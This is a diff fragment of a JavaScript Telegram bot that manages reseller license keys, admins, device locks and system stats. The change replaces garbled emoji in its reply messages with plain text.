     const adminData = await AdminModel.findOneAndUpdate({ userId: targetId }, { $inc: { credits: addAmt } }, { new: true });
-    if (adminData) bot.sendMessage(chatId, `вњ… +${addAmt} to ${targetId}. New: ${adminData.credits}`);
-    else bot.sendMessage(chatId, "вќЊ Admin not found.");
-  } catch (e) { bot.sendMessage(chatId, "вљ пёЏ Error."); }
+    if (adminData) bot.sendMessage(chatId, `+${addAmt} to ${targetId}. New: ${adminData.credits}`);
+    else bot.sendMessage(chatId, "Admin not found.");
+  } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
 bot.onText(/\/deladmin(?: (.+))?/, async (msg, match) => {
   const chatId = msg.from.id;
-  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "вќЊ Sirf Owner!");
+  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "Sirf Owner!");
   const targetId = parseInt(match[1]);
-  if (!targetId || isNaN(targetId)) return bot.sendMessage(chatId, "вљ пёЏ Usage: /deladmin 123");
+  if (!targetId || isNaN(targetId)) return bot.sendMessage(chatId, "Usage: /deladmin 123");
   try {
     const deleted = await AdminModel.findOneAndDelete({ userId: targetId });
-    bot.sendMessage(chatId, deleted ? `вњ… Removed ${targetId}.` : "вќЊ Not found.");
-  } catch (e) { bot.sendMessage(chatId, "вљ пёЏ Error."); }
+    bot.sendMessage(chatId, deleted ? `Removed ${targetId}.` : "Not found.");
+  } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
 bot.onText(/\/adminlist/, async (msg) => {
   const chatId = msg.from.id;
-  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "вќЊ Sirf Owner!");
+  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "Sirf Owner!");
   try {
     const admins = await AdminModel.find({});
-    let msgText = `рџ‘‘ Owner: ${MAIN_OWNER_ID}\n\nрџ›ЎпёЏ Admins:\n`;
+    let msgText = `Owner: ${MAIN_OWNER_ID}\n\nAdmins:\n`;
     if (admins.length === 0) msgText += "None.";
     else admins.forEach((adm, i) => { msgText += `${i + 1}. ${adm.userId} | ${adm.credits}\n`; });
     bot.sendMessage(chatId, msgText);
-  } catch (e) { bot.sendMessage(chatId, "вљ пёЏ Error."); }
+  } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
 bot.onText(/\/reset (.+)/, async (msg, match) => {
   const chatId = msg.from.id;
-  if (!(await isAdmin(chatId))) return bot.sendMessage(chatId, "вќЊ Unauthorized!");
+  if (!(await isAdmin(chatId))) return bot.sendMessage(chatId, "Unauthorized!");
   const targetKey = match[1].trim().toUpperCase();
   try {
     const k = await KeyModel.findOne({ key: targetKey });
-    if (!k) return bot.sendMessage(chatId, "вќЊ Not found!");
-    if (chatId !== MAIN_OWNER_ID && k.createdBy !== chatId) return bot.sendMessage(chatId, `вќЊ Can only reset your own keys.`);
+    if (!k) return bot.sendMessage(chatId, "Not found!");
+    if (chatId !== MAIN_OWNER_ID && k.createdBy !== chatId) return bot.sendMessage(chatId, `Can only reset your own keys.`);
     k.hwid = null;
     k.hwids = [];
     await k.save();
-    bot.sendMessage(chatId, `вњ… HWID Reset! ${targetKey} unlocked (all devices cleared).`);
-  } catch (e) { bot.sendMessage(chatId, "вљ пёЏ Error."); }
+    bot.sendMessage(chatId, `HWID Reset! ${targetKey} unlocked (all devices cleared).`);
+  } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
 bot.onText(/\/mykeys/, async (msg) => {
   const chatId = msg.from.id;
-  if (!(await isAdmin(chatId))) return bot.sendMessage(chatId, "вќЊ Unauthorized!");
+  if (!(await isAdmin(chatId))) return bot.sendMessage(chatId, "Unauthorized!");
   try {
     const keys = await KeyModel.find({ createdBy: chatId }).sort({ expiry: -1 }).limit(25);
-    if (keys.length === 0) return bot.sendMessage(chatId, "рџ“‚ No keys yet.");
-    let m = "рџ“‹ YOUR KEYS (Last 25):\n\n";
+    if (keys.length === 0) return bot.sendMessage(chatId, "No keys yet.");
+    let m = "YOUR KEYS (Last 25):\n\n";
     keys.forEach((k, i) => {
       const st = buildKeyStatus(k);
-      const icon = st.isPaused ? "вЏёпёЏ" : (st.expired ? "рџ”ґ" : "рџџў");
+      const icon = st.isPaused ? "PAUSED" : (st.expired ? "EXPIRED" : "ACTIVE");
       const lock = deviceLimitLabel(k.deviceLimit);
       m += `${i + 1}. ${k.key} [${k.panel}] | ${k.durationLabel || '?'} | ${icon} ${lock}\n`;
     });
     bot.sendMessage(chatId, m);
-  } catch (e) { bot.sendMessage(chatId, "вљ пёЏ Error."); }
+  } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
 bot.onText(/\/pausekeys/, async (msg) => {
   const chatId = msg.from.id;
-  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "вќЊ Sirf Owner!");
+  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "Sirf Owner!");
   try {
     const currentTime = serverNow();
     const activeKeys = await KeyModel.find({ isPaused: false, expiry: { $gt: currentTime } });
     let count = 0;
     for (const k of activeKeys) { k.pausedRemainingTime = k.expiry - currentTime; k.isPaused = true; await k.save(); count++; }
-    bot.sendMessage(chatId, `вЏёпёЏ ${count} keys paused!`);
-  } catch (e) { bot.sendMessage(chatId, "вљ пёЏ Error."); }
+    bot.sendMessage(chatId, `${count} keys paused!`);
+  } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
 bot.onText(/\/unpausekeys/, async (msg) => {
   const chatId = msg.from.id;
-  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "вќЊ Sirf Owner!");
+  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "Sirf Owner!");
   try {
     const pausedKeys = await KeyModel.find({ isPaused: true });
     const currentTime = serverNow();
     let count = 0;
     for (const k of pausedKeys) { k.expiry = currentTime + (k.pausedRemainingTime || 0); k.isPaused = false; k.pausedRemainingTime = 0; await k.save(); count++; }
-    bot.sendMessage(chatId, `в–¶пёЏ ${count} keys resumed!`);
-  } catch (e) { bot.sendMessage(chatId, "вљ пёЏ Error."); }
+    bot.sendMessage(chatId, `${count} keys resumed!`);
+  } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
 bot.onText(/\/resellerstats/, async (msg) => {
   const chatId = msg.from.id;
-  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "вќЊ Sirf Owner!");
+  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "Sirf Owner!");
   try {
     const stats = await KeyModel.aggregate([{ $group: { _id: "$createdBy", totalKeys: { $sum: 1 } } }, { $sort: { totalKeys: -1 } }]);
-    let m = "рџ“Љ RESELLER STATS:\n\n";
+    let m = "RESELLER STATS:\n\n";
     stats.forEach((st, idx) => {
       const nameLabel = (st._id === MAIN_OWNER_ID) ? "Main Owner" : `Admin ${st._id}`;
-      m += `${idx + 1}. ${nameLabel} вЂ” ${st.totalKeys} keys\n`;
+      m += `${idx + 1}. ${nameLabel} - ${st.totalKeys} keys\n`;
     });
     bot.sendMessage(chatId, m);
-  } catch (e) { bot.sendMessage(chatId, "вљ пёЏ Error."); }
+  } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
 bot.onText(/\/resellerkeys(?: (.+))?/, async (msg, match) => {
   const chatId = msg.from.id;
-  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "вќЊ Sirf Owner!");
+  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "Sirf Owner!");
   const resellerId = parseInt(match[1]);
-  if (!resellerId || isNaN(resellerId)) return bot.sendMessage(chatId, "вљ пёЏ Usage: /resellerkeys 123");
+  if (!resellerId || isNaN(resellerId)) return bot.sendMessage(chatId, "Usage: /resellerkeys 123");
   try {
     const keys = await KeyModel.find({ createdBy: resellerId }).sort({ expiry: -1 }).limit(25);
-    if (keys.length === 0) return bot.sendMessage(chatId, "рџ“‚ No keys.");
-    let m = `рџ“‹ Keys by ${resellerId}:\n\n`;
+    if (keys.length === 0) return bot.sendMessage(chatId, "No keys.");
+    let m = `Keys by ${resellerId}:\n\n`;
     keys.forEach((k, i) => {
       const st = buildKeyStatus(k);
-      const s = st.isPaused ? "вЏёпёЏ" : (st.expired ? "рџ”ґ" : "рџџў");
+      const s = st.isPaused ? "PAUSED" : (st.expired ? "EXPIRED" : "ACTIVE");
       const l = deviceLimitLabel(k.deviceLimit);
       m += `${i + 1}. ${k.key} [${k.panel}] (${s} ${l})\n`;
     });
     bot.sendMessage(chatId, m);
-  } catch (e) { bot.sendMessage(chatId, "вљ пёЏ Error."); }
+  } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
 bot.onText(/\/resellerdelkeys(?: (.+))?/, async (msg, match) => {
   const chatId = msg.from.id;
-  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "вќЊ Sirf Owner!");
+  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "Sirf Owner!");
   const resellerId = parseInt(match[1]);
-  if (!resellerId || isNaN(resellerId)) return bot.sendMessage(chatId, "вљ пёЏ Usage: /resellerdelkeys 123");
+  if (!resellerId || isNaN(resellerId)) return bot.sendMessage(chatId, "Usage: /resellerdelkeys 123");
   try {
     const result = await KeyModel.deleteMany({ createdBy: resellerId });
-    bot.sendMessage(chatId, `вњ… Deleted ${result.deletedCount} keys of ${resellerId}.`);
-  } catch (e) { bot.sendMessage(chatId, "вљ пёЏ Error."); }
+    bot.sendMessage(chatId, `Deleted ${result.deletedCount} keys of ${resellerId}.`);
+  } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
 bot.onText(/\/delallkeys/, async (msg) => {
   const chatId = msg.from.id;
-  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "вќЊ Sirf Owner!");
+  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "Sirf Owner!");
   try {
     const result = await KeyModel.deleteMany({});
-    bot.sendMessage(chatId, `рџ—‘пёЏ Deleted ${result.deletedCount} keys!`);
-  } catch (e) { bot.sendMessage(chatId, "вљ пёЏ Error."); }
+    bot.sendMessage(chatId, `Deleted ${result.deletedCount} keys!`);
+  } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
 bot.onText(/\/deloldkeys/, async (msg) => {
   const chatId = msg.from.id;
-  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "вќЊ Sirf Owner!");
+  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "Sirf Owner!");
   try {
     const currentTime = serverNow();
     const result = await KeyModel.deleteMany({ expiry: { $lt: currentTime }, isPaused: false });
-    bot.sendMessage(chatId, `рџ§№ Removed ${result.deletedCount} expired keys!`);
-  } catch (e) { bot.sendMessage(chatId, "вљ пёЏ Error."); }
+    bot.sendMessage(chatId, `Removed ${result.deletedCount} expired keys!`);
+  } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
 bot.onText(/\/allkeys/, async (msg) => {
   const chatId = msg.from.id;
-  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "вќЊ Sirf Owner!");
+  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "Sirf Owner!");
   try {
     const keys = await KeyModel.find({}).sort({ expiry: -1 }).limit(25);
-    if (keys.length === 0) return bot.sendMessage(chatId, "рџ“‚ No keys.");
-    let m = "рџ“‹ ALL RECENT KEYS (Max 25):\n\n";
+    if (keys.length === 0) return bot.sendMessage(chatId, "No keys.");
+    let m = "ALL RECENT KEYS (Max 25):\n\n";
     keys.forEach((k, i) => {
       const st = buildKeyStatus(k);
-      const s = st.isPaused ? "вЏёпёЏ" : (st.expired ? "рџ”ґ" : "рџџў");
+      const s = st.isPaused ? "PAUSED" : (st.expired ? "EXPIRED" : "ACTIVE");
       const l = deviceLimitLabel(k.deviceLimit);
       m += `${i + 1}. ${k.key} [${k.panel}] (${s} ${l}) [${k.createdBy}]\n`;
     });
     bot.sendMessage(chatId, m);
-  } catch (e) { bot.sendMessage(chatId, "вљ пёЏ Error."); }
+  } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
 bot.onText(/\/systemstats/, async (msg) => {
   const chatId = msg.from.id;
-  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "вќЊ Sirf Owner!");
+  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "Sirf Owner!");
   try {
     const totalKeys = await KeyModel.countDocuments();
     const pausedKeysCount = await KeyModel.countDocuments({ isPaused: true });
@@ -1870,34 +1877,34 @@ bot.onText(/\/systemstats/, async (msg) => {
     const totalAdmins = await AdminModel.countDocuments();
     const maintenanceStatus = await isMaintenanceMode();
     const offsetsPaused = await isOffsetsPaused();
-    let statsMsg = "рџ“Љ SYSTEM STATS рџ“Љ\n\n";
-    statsMsg += `рџ”§ Maintenance: ${maintenanceStatus ? 'рџ”’ ON' : 'рџ”“ OFF'}\n`;
-    statsMsg += `вљ™пёЏ Offsets: ${offsetsPaused ? 'рџ”ґ PAUSED' : 'рџџў ACTIVE'}\n`;
-    statsMsg += `рџ“¦ Total Keys: ${totalKeys}\n`;
-    statsMsg += `рџџў Active: ${activeKeys}\n`;
-    statsMsg += `вЏёпёЏ Paused: ${pausedKeysCount}\n`;
-    statsMsg += `рџ”ґ Expired: ${expiredKeys}\n`;
-    statsMsg += `рџ”’ Locked: ${lockedKeys}\n`;
-    statsMsg += `в™ѕпёЏ Unlimited: ${unlimitedKeys}\n`;
-    statsMsg += `рџ‘Ґ Admins: ${totalAdmins}\n`;
-    statsMsg += `рџ“± Online: ${[...activeDevices.values()].filter(d => Date.now() - d.lastSeen < DEVICE_TIMEOUT_MS).length}\n`;
+    let statsMsg = "SYSTEM STATS\n\n";
+    statsMsg += `Maintenance: ${maintenanceStatus ? 'ON' : 'OFF'}\n`;
+    statsMsg += `Offsets: ${offsetsPaused ? 'PAUSED' : 'ACTIVE'}\n`;
+    statsMsg += `Total Keys: ${totalKeys}\n`;
+    statsMsg += `Active: ${activeKeys}\n`;
+    statsMsg += `Paused: ${pausedKeysCount}\n`;
+    statsMsg += `Expired: ${expiredKeys}\n`;
+    statsMsg += `Locked: ${lockedKeys}\n`;
+    statsMsg += `Unlimited: ${unlimitedKeys}\n`;
+    statsMsg += `Admins: ${totalAdmins}\n`;
+    statsMsg += `Online: ${[...activeDevices.values()].filter(d => Date.now() - d.lastSeen < DEVICE_TIMEOUT_MS).length}\n`;
     bot.sendMessage(chatId, statsMsg);
-  } catch (e) { bot.sendMessage(chatId, "вљ пёЏ Error."); }
+  } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
 bot.onText(/\/broadcast(?: (.+))?/, async (msg, match) => {
   const chatId = msg.from.id;
-  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "вќЊ Sirf Owner!");
+  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "Sirf Owner!");
   const broadcastMsg = match[1] ? match[1].trim() : "";
-  if (!broadcastMsg) return bot.sendMessage(chatId, "вљ пёЏ Usage: /broadcast Your message");
+  if (!broadcastMsg) return bot.sendMessage(chatId, "Usage: /broadcast Your message");
   try {
     const admins = await AdminModel.find({});
     let count = 0;
     for (const admin of admins) {
-      try { await bot.sendMessage(admin.userId, `рџ“ў ANNOUNCEMENT:\n\n${broadcastMsg}`); count++; } catch (err) {}
+      try { await bot.sendMessage(admin.userId, `ANNOUNCEMENT:\n\n${broadcastMsg}`); count++; } catch (err) {}
     }
-    bot.sendMessage(chatId, `вњ… Sent to ${count} admins!`);
-  } catch (e) { bot.sendMessage(chatId, "вљ пёЏ Error."); }
+    bot.sendMessage(chatId, `Sent to ${count} admins!`);
+  } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
 // --- SAFETY ---
